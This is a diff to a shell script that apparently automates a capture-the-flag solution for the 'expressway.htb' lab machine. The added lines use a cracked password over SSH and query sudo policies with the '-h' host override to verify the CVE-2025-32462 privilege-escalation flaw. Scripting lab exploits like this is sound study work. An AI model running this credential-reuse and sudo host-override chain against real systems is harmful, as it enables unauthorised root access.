@@ -36,6 +36,9 @@ HOSTNAME_CLUE="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "grep 
 test "$HOSTNAME_CLUE" = "offramp.expressway.htb"
 
 echo "[6/7] Verify CVE-2025-32462 with both vulnerable sudo binaries"
+LOCAL_POLICY="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" '/usr/bin/sudo -n -l' 2>&1 || true)"
+REMOTE_POLICY="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "/usr/bin/sudo -n -l -h $HOSTNAME_CLUE" 2>&1)"
+printf '%s\n' "Local sudo policy: $LOCAL_POLICY" "Offramp sudo policy: $REMOTE_POLICY"
 if sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" '/usr/bin/sudo -n /usr/bin/id -u' >/dev/null 2>&1; then
     echo "Unexpected: sudo without a host override succeeded"
     exit 1
